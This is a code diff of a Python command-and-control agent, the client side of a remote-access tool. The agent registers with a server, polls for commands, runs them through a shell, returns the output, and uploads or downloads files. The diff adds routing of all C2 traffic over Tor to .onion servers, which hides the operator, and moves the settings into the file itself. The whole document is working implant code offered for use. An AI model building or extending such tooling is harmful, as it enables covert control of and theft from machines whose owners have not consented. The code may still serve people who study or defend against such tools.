@@ -14,7 +14,7 @@ import subprocess
 import requests
 import socket
 from datetime import datetime
-from config import AgentConfig, t
+from urllib.parse import urlsplit
 try:
     from cryptography.hazmat.primitives.ciphers.aead import AESGCM
     import base64
@@ -22,23 +22,309 @@ except ImportError:
     print("[!] cryptography library not found. Running without E2E encryption.")
     AESGCM = None
 
+try:
+    from torv3 import TorClient, TorError, TorStreamError
+    from torv3.directory import parse_http_response
+    from torv3.transport import CircuitStream, TLSStream
+    TORV3_AVAILABLE = True
+except ImportError:
+    print("[!] torv3 library not found. .onion C2 servers will not work.")
+    TORV3_AVAILABLE = False
+
+
+# =============================================================================
+# Configuration - edit these values to configure the agent
+# =============================================================================
+
+# Server Configuration
+SERVER_URL = "http://127.0.0.1:8000"
+AGENT_UUID = ""  # Leave empty to reuse the saved UUID or generate a new one
+
+# Timing Configuration (in seconds)
+HEARTBEAT_INTERVAL = 10
+COMMAND_TIMEOUT = 30
+
+# Language Configuration (en or es)
+LANGUAGE = "en"
+
+# Logging Configuration
+LOG_LEVEL = "INFO"
+LOG_FILE = ""
+
+# Retry Configuration
+MAX_RETRIES = 3
+RETRY_DELAY = 5
+
+# E2E Encryption Key (32 bytes base64 encoded) - leave empty to disable encryption
+ENCRYPTION_KEY = ""
+
+# Tor Configuration - used when SERVER_URL is a .onion address
+TOR_TIMEOUT = 120                 # per-operation budget in seconds (onion circuits are slow)
+TOR_MAX_RESPONSE_BYTES = 64 * 1024 * 1024
+
+# File that stores the agent UUID between runs
+UUID_FILE = ".agent_uuid"
+
+
+# Language translations
+TRANSLATIONS = {
+    'en': {
+        'banner': 'C2 Agent - Professional Command & Control',
+        'server': 'Server',
+        'starting': 'Starting agent...',
+        'registered': 'Agent registered successfully',
+        'uuid': 'UUID',
+        'hostname': 'Hostname',
+        'platform': 'Platform',
+        'active': 'Agent is now active. Press Ctrl+C to stop.',
+        'received_commands': 'Received {count} pending command(s)',
+        'executing': 'Executing: {command}',
+        'executed': 'Command executed',
+        'failed': 'Command failed',
+        'result_submitted': 'Result submitted for command {id}',
+        'registration_failed': 'Registration failed',
+        'heartbeat_failed': 'Heartbeat failed',
+        'stopped': 'Agent stopped by user',
+        'error': 'Error',
+    },
+    'es': {
+        'banner': 'Agente C2 - Comando y Control Profesional',
+        'server': 'Servidor',
+        'starting': 'Iniciando agente...',
+        'registered': 'Agente registrado exitosamente',
+        'uuid': 'UUID',
+        'hostname': 'Nombre del Host',
+        'platform': 'Plataforma',
+        'active': 'El agente está activo. Presiona Ctrl+C para detener.',
+        'received_commands': 'Recibidos {count} comando(s) pendiente(s)',
+        'executing': 'Ejecutando: {command}',
+        'executed': 'Comando ejecutado',
+        'failed': 'Comando fallido',
+        'result_submitted': 'Resultado enviado para comando {id}',
+        'registration_failed': 'Registro fallido',
+        'heartbeat_failed': 'Latido fallido',
+        'stopped': 'Agente detenido por el usuario',
+        'error': 'Error',
+    }
+}
+
+
+def get_translation(key: str, lang: str = None, **kwargs) -> str:
+    """Get translated string"""
+    if lang is None:
+        lang = LANGUAGE
+
+    translation = TRANSLATIONS.get(lang, TRANSLATIONS['en']).get(key, key)
+
+    if kwargs:
+        return translation.format(**kwargs)
+
+    return translation
+
+
+def t(key: str, **kwargs) -> str:
+    """Shorthand for get_translation"""
+    return get_translation(key, **kwargs)
+
+
+class HttpResponse:
+    """Minimal requests-like response wrapping a torv3 result dict."""
+
+    def __init__(self, result):
+        self.status_code = int(result.get("status") or 0)
+        self.headers = result.get("headers") or {}
+        self.content = result.get("body") or b""
+        self.text = self.content.decode("utf-8", errors="replace")
+        self.url = result.get("url", "")
+
+    def json(self):
+        return json.loads(self.text)
+
+    def iter_content(self, chunk_size=8192):
+        for start in range(0, len(self.content), chunk_size):
+            yield self.content[start:start + chunk_size]
+
+
+if TORV3_AVAILABLE:
+    class TorHTTPClient(TorClient):
+        """torv3 client that can also send POST requests.
+
+        torv3 1.0 hardcodes an HTTP GET request line in
+        ``TorClient._http_exchange``, so this subclass replaces that method with
+        the same circuit/stream read loop while honouring the method, body and
+        content headers passed to ``call()``.
+        """
+
+        method = "GET"
+        body = None
+        extra_headers = {}
+
+        def call(self, method, url, body=None, headers=None, timeout=45.0,
+                 max_bytes=8 * 1024 * 1024):
+            self.method = method.upper()
+            self.body = body
+            self.extra_headers = headers or {}
+            try:
+                return self._request_once(
+                    url,
+                    allow_clearnet=False,
+                    timeout=timeout,
+                    max_bytes=max_bytes,
+                    client_auth_key=None,
+                )
+            finally:
+                self.method = "GET"
+                self.body = None
+                self.extra_headers = {}
+
+        def _http_exchange(self, circuit, stream_id, host, port, path, timeout,
+                           max_bytes, tls):
+            default_port = 443 if tls else 80
+            authority = host + ("" if port == default_port else f":{port}")
+            lines = [
+                f"{self.method} {path} HTTP/1.0",
+                f"Host: {authority}",
+                "User-Agent: torv3-python/1.0",
+                "Accept: */*",
+                "Accept-Encoding: identity",
+                "Connection: close",
+            ]
+            lines.extend(f"{key}: {value}" for key, value in self.extra_headers.items())
+            if self.body is not None:
+                lines.append(f"Content-Length: {len(self.body)}")
+            raw_request = ("\r\n".join(lines) + "\r\n\r\n").encode() + (self.body or b"")
+
+            stream = CircuitStream(circuit, stream_id)
+            tls_stream = None
+            if tls:
+                tls_stream = TLSStream(stream, host, verify=not host.endswith(".onion"),
+                                       timeout=timeout)
+                tls_stream.write(raw_request)
+            else:
+                circuit.send_data(stream_id, raw_request)
+
+            deadline = time.monotonic() + timeout
+            raw = bytearray()
+            while time.monotonic() < deadline:
+                remaining = max(0.5, deadline - time.monotonic())
+                try:
+                    if tls_stream is not None:
+                        chunk = tls_stream.read(remaining)
+                    else:
+                        chunk = circuit.read_stream_data(stream_id, remaining)
+                except TorStreamError:
+                    break
+                if not chunk:
+                    continue
+                raw += chunk
+                if len(raw) > max_bytes:
+                    raise TorError(f"Response exceeds the {max_bytes}-byte limit")
+                if b"\r\n\r\n" in raw:
+                    parsed = parse_http_response(bytes(raw))
+                    length = (parsed["headers"].get("content-length") or [None])[0]
+                    if length is not None and len(parsed["body"]) >= int(length):
+                        break
+                    encoding = (parsed["headers"].get("transfer-encoding") or [""])[0]
+                    if "chunked" in encoding.lower() and raw.endswith(b"0\r\n\r\n"):
+                        break
+
+            if tls_stream is not None:
+                tls_stream.close()
+            circuit.close_stream(stream_id)
+            return parse_http_response(bytes(raw))
+
+
+class AgentHTTP:
+    """HTTP client for the C2 server.
+
+    Uses ``requests`` for normal URLs and the torv3 client for ``.onion``
+    addresses, so C2 traffic never leaves the Tor network in that case.
+    """
+
+    def __init__(self, timeout=10):
+        self.timeout = timeout
+        self._tor = None
+
+    @staticmethod
+    def is_onion(url):
+        host = urlsplit(url).hostname or ""
+        return host.lower().endswith(".onion")
+
+    def _tor_client(self):
+        if not TORV3_AVAILABLE:
+            raise RuntimeError(
+                "torv3 is required for .onion servers: "
+                "pip install git+https://github.com/NoxCreations/torv3py.git"
+            )
+        if self._tor is None:
+            print("[i] Building Tor circuits through torv3...")
+            self._tor = TorHTTPClient.create()
+        return self._tor
+
+    @staticmethod
+    def _encode_body(url, json=None, data=None, files=None):
+        """Build the request body and content headers with requests' encoders."""
+        prepared = requests.Request(
+            "POST", url, json=json, data=data, files=files
+        ).prepare()
+        headers = {}
+        content_type = prepared.headers.get("Content-Type")
+        if content_type:
+            headers["Content-Type"] = content_type
+        return prepared.body, headers
+
+    def request(self, method, url, timeout=None, json=None, data=None,
+                files=None, stream=False):
+        timeout = timeout or self.timeout
+
+        if not self.is_onion(url):
+            return requests.request(
+                method, url, timeout=timeout, json=json, data=data,
+                files=files, stream=stream
+            )
+
+        if method.upper() == "POST":
+            body, headers = self._encode_body(url, json=json, data=data, files=files)
+        else:
+            body, headers = None, {}
+
+        result = self._tor_client().call(
+            method,
+            url,
+            body=body,
+            headers=headers,
+            timeout=max(timeout, TOR_TIMEOUT),
+            max_bytes=TOR_MAX_RESPONSE_BYTES,
+        )
+        return HttpResponse(result)
+
+    def get(self, url, **kwargs):
+        return self.request("GET", url, **kwargs)
+
+    def post(self, url, **kwargs):
+        return self.request("POST", url, **kwargs)
+
+
 class C2Agent:
     def __init__(self, server_url=None, agent_uuid=None, encryption_key=None):
         """
         Initialize C2 Agent
         """
-        # Load from config if not provided
-        self.server_url = (server_url or AgentConfig.SERVER_URL).rstrip('/')
-        self.agent_uuid = agent_uuid or AgentConfig.AGENT_UUID or str(uuid.uuid4())
-        self.heartbeat_interval = AgentConfig.HEARTBEAT_INTERVAL
+        # Values come from the configuration block at the top of this file
+        self.server_url = (server_url or SERVER_URL).rstrip('/')
+        self.agent_uuid = agent_uuid or AGENT_UUID or self._load_uuid() or str(uuid.uuid4())
+        self.heartbeat_interval = HEARTBEAT_INTERVAL
+        self.command_timeout = COMMAND_TIMEOUT
         self.registered = False
+
+        # Routes C2 traffic through torv3 when the server is a .onion address
+        self.http = AgentHTTP()
+        if self.http.is_onion(self.server_url):
+            print("[i] .onion server - C2 traffic will be routed through Tor")
         
         # Encryption
-        self.encryption_key = encryption_key or AgentConfig.load_from_file() or os.getenv("C2_ENCRYPTION_KEY")
-        # Re-check AgentConfig after load_from_file possibly called elsewhere or handle it ಇಲ್ಲಿ
-        # Actually, let's just use the provided encryption_key if any, else env
-        if not encryption_key:
-            encryption_key = os.getenv("C2_ENCRYPTION_KEY")
+        encryption_key = encryption_key or ENCRYPTION_KEY
+        self.encryption_key = encryption_key
 
         self.aesgcm = None
         if encryption_key and AESGCM:
@@ -53,7 +339,7 @@ class C2Agent:
                 print(f"[!] Key was: {encryption_key[:5]}...{encryption_key[-5:]}")
         else:
             if not encryption_key:
-                print("[!] C2_ENCRYPTION_KEY not set. Running without E2E encryption.")
+                print("[!] ENCRYPTION_KEY is empty. Running without E2E encryption.")
             if not AESGCM:
                 print("[!] cryptography library missing. Running without E2E encryption.")
         
@@ -85,26 +371,23 @@ class C2Agent:
         except Exception as e:
             return {'error': str(e)}
     
-    def _persist_uuid(self, env_file='.env'):
-        """Save the agent UUID to the .env file so it survives restarts."""
+    def _load_uuid(self, uuid_file=UUID_FILE):
+        """Read the agent UUID saved by a previous run, if any."""
         try:
-            lines = []
-            if os.path.exists(env_file):
-                with open(env_file, 'r') as f:
-                    lines = f.readlines()
-
-            uuid_line = f'C2_AGENT_UUID={self.agent_uuid}\n'
-            for i, line in enumerate(lines):
-                if line.startswith('C2_AGENT_UUID='):
-                    lines[i] = uuid_line
-                    break
-            else:
-                lines.append(uuid_line)
-
-            with open(env_file, 'w') as f:
-                f.writelines(lines)
+            if os.path.exists(uuid_file):
+                with open(uuid_file, 'r') as f:
+                    return f.read().strip() or None
         except Exception as e:
-            print(f"[!] Could not persist UUID to {env_file}: {e}")
+            print(f"[!] Could not read UUID from {uuid_file}: {e}")
+        return None
+
+    def _persist_uuid(self, uuid_file=UUID_FILE):
+        """Save the agent UUID so it survives restarts."""
+        try:
+            with open(uuid_file, 'w') as f:
+                f.write(f'{self.agent_uuid}\n')
+        except Exception as e:
+            print(f"[!] Could not persist UUID to {uuid_file}: {e}")
 
     def register(self):
         """Register agent with C2 server"""
@@ -118,7 +401,7 @@ class C2Agent:
                 'metadata': self.get_metadata(),
             }
 
-            response = requests.post(
+            response = self.http.post(
                 f"{self.server_url}/api/c2/agents/register",
                 json=payload,
                 timeout=10
@@ -150,7 +433,7 @@ class C2Agent:
     def heartbeat(self):
         """Send heartbeat and get pending commands"""
         try:
-            response = requests.post(
+            response = self.http.post(
                 f"{self.server_url}/api/c2/agents/{self.agent_uuid}/heartbeat",
                 timeout=10
             )
@@ -210,7 +493,7 @@ class C2Agent:
                 shell=True,
                 capture_output=True,
                 text=True,
-                timeout=30
+                timeout=self.command_timeout
             )
             
             output = result.stdout + result.stderr
@@ -225,7 +508,7 @@ class C2Agent:
             
         except subprocess.TimeoutExpired:
             return {
-                'output': 'Command execution timed out (30s)',
+                'output': f'Command execution timed out ({self.command_timeout}s)',
                 'status': 'failed'
             }
         except Exception as e:
@@ -255,7 +538,7 @@ class C2Agent:
                 'is_encrypted': is_encrypted
             }
             
-            response = requests.post(
+            response = self.http.post(
                 f"{self.server_url}/api/c2/agents/{self.agent_uuid}/commands/{command_id}/result",
                 json=payload,
                 timeout=10
@@ -277,7 +560,7 @@ class C2Agent:
         try:
             print(f"[>] Downloading file: {local_name} ({file_uuid})")
             
-            response = requests.get(
+            response = self.http.get(
                 f"{self.server_url}/api/c2/files/download/{file_uuid}",
                 stream=True,
                 timeout=30
@@ -308,7 +591,7 @@ class C2Agent:
                 files = {'file': f}
                 data = {'command_id': command_id}
                 
-                response = requests.post(
+                response = self.http.post(
                     f"{self.server_url}/api/c2/agents/{self.agent_uuid}/files/upload",
                     files=files,
                     data=data,
@@ -484,20 +767,13 @@ class C2Agent:
 
 def main():
     """Main entry point"""
-    # Load .env FIRST so all os.getenv() calls below pick up the saved values
-    AgentConfig.load_from_file('.env')
-
-    SERVER_URL     = os.getenv("C2_SERVER_URL")
-    ENCRYPTION_KEY = os.getenv("C2_ENCRYPTION_KEY")
-    # Read UUID AFTER load_from_file — AgentConfig.AGENT_UUID is a stale class-level
-    # attribute evaluated at import time, so we must use os.getenv directly here.
-    AGENT_UUID     = os.getenv("C2_AGENT_UUID")
+    server_url = SERVER_URL
 
     # CLI argument overrides the server URL
     if len(sys.argv) > 1:
-        SERVER_URL = sys.argv[1]
+        server_url = sys.argv[1]
 
-    agent = C2Agent(SERVER_URL, agent_uuid=AGENT_UUID, encryption_key=ENCRYPTION_KEY)
+    agent = C2Agent(server_url)
     agent.run()
 
 
